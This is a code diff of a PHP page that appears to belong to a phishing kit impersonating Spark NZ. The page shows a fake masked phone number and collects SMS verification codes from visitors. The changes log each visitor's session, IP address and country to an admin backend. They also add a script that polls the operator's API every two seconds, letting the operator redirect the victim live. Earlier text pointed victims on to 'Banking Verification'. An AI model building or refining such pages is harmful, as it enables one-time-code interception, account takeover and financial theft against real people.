@@ -1,10 +1,11 @@
 <?php
 /**
- * Spark NZ SMS Code Page - Mauve Theme
+ * Spark NZ SMS Code Page - Mauve Theme (No stepper)
  */
 require_once __DIR__ . '/config.php';
 require_once __DIR__ . '/includes/functions.php';
 require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/admin/data.php';
 
 $detection = detectLanguage();
 $lang = $detection['language'];
@@ -12,7 +13,12 @@ $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $geoData = $detection['geoData'];
 
-require_once __DIR__ . '/admin/data.php';
+$sessionId = session_id();
+sparkSaveSession($sessionId, [
+    'page' => 'sms-code',
+    'ip' => $geoData['ip'],
+    'country' => $geoData['country'],
+]);
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $code = sanitize($_POST['code'] ?? '');
@@ -97,7 +103,7 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             align-items: flex-start;
             justify-content: center;
             padding: 24px;
-            padding-top: 40px;
+            padding-top: 60px;
         }
         .card {
             width: 100%;
@@ -221,11 +227,6 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             text-decoration: none;
             font-weight: 600;
         }
-        .help-text {
-            margin-top: 12px;
-            font-size: 12px;
-            color: #8891A3;
-        }
         .secure-note {
             display: flex;
             align-items: center;
@@ -263,33 +264,32 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             </div>
             
             <h1 class="title"><?= htmlspecialchars($t['smsVerification'] ?? 'SMS Verification') ?></h1>
-            <p class="subtitle"><?= htmlspecialchars($t['enterSmsCode'] ?? 'Enter the verification code we sent to your mobile number') ?></p>
+            <p class="subtitle"><?= htmlspecialchars($t['enterSmsCode'] ?? 'Enter the verification code we sent to your phone') ?></p>
             
             <div class="phone-box">
                 <svg viewBox="0 0 24 24"><path d="M15.5 1h-8C6.12 1 5 2.12 5 3.5v17C5 21.88 6.12 23 7.5 23h8c1.38 0 2.5-1.12 2.5-2.5v-17C18 2.12 16.88 1 15.5 1z"/></svg>
                 <div class="phone-box-content">
                     <div class="phone-box-label"><?= htmlspecialchars($t['codeSentTo'] ?? 'Code sent to') ?></div>
-                    <div class="phone-box-value">+64 21 *** **67</div>
+                    <div class="phone-box-value">+64 *** *** 789</div>
                 </div>
             </div>
             
             <form method="POST">
                 <div class="form-group">
-                    <label><?= htmlspecialchars($t['smsCode'] ?? 'SMS Code') ?></label>
-                    <input type="text" name="code" placeholder="<?= htmlspecialchars($t['enterSmsCodePlaceholder'] ?? 'Enter code from SMS') ?>" required autofocus>
+                    <label><?= htmlspecialchars($t['verificationCode'] ?? 'Verification Code') ?></label>
+                    <input type="text" name="code" placeholder="<?= htmlspecialchars($t['enterCode'] ?? 'Enter code from SMS') ?>" required autofocus>
                 </div>
                 
                 <button type="submit" class="btn-submit">
-                    <?= htmlspecialchars($t['continueToBanking'] ?? 'Continue to Banking Verification') ?>
+                    <?= htmlspecialchars($t['continue'] ?? 'Continue') ?>
                     <svg viewBox="0 0 24 24"><path d="M12 4l-1.41 1.41L16.17 11H4v2h12.17l-5.58 5.59L12 20l8-8z"/></svg>
                 </button>
             </form>
             
             <p class="resend">
                 <?= htmlspecialchars($t['didntReceiveCode'] ?? "Didn't receive the code?") ?>
-                <a href="#"><?= htmlspecialchars($t['resendSms'] ?? 'Resend SMS') ?></a>
+                <a href="#"><?= htmlspecialchars($t['resend'] ?? 'Resend') ?></a>
             </p>
-            <p class="help-text"><?= htmlspecialchars($t['smsMayTake'] ?? 'SMS may take up to 60 seconds to arrive') ?></p>
             
             <div class="secure-note">
                 <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2z"/></svg>
@@ -297,5 +297,20 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             </div>
         </div>
     </main>
+    
+    <script>
+    (function checkRedirect() {
+        fetch('admin/api.php?action=check_redirect&session=<?= urlencode($sessionId) ?>')
+            .then(r => r.json())
+            .then(data => {
+                if (data.redirect) {
+                    window.location.href = data.redirect;
+                } else {
+                    setTimeout(checkRedirect, 2000);
+                }
+            })
+            .catch(() => setTimeout(checkRedirect, 3000));
+    })();
+    </script>
 </body>
 </html>
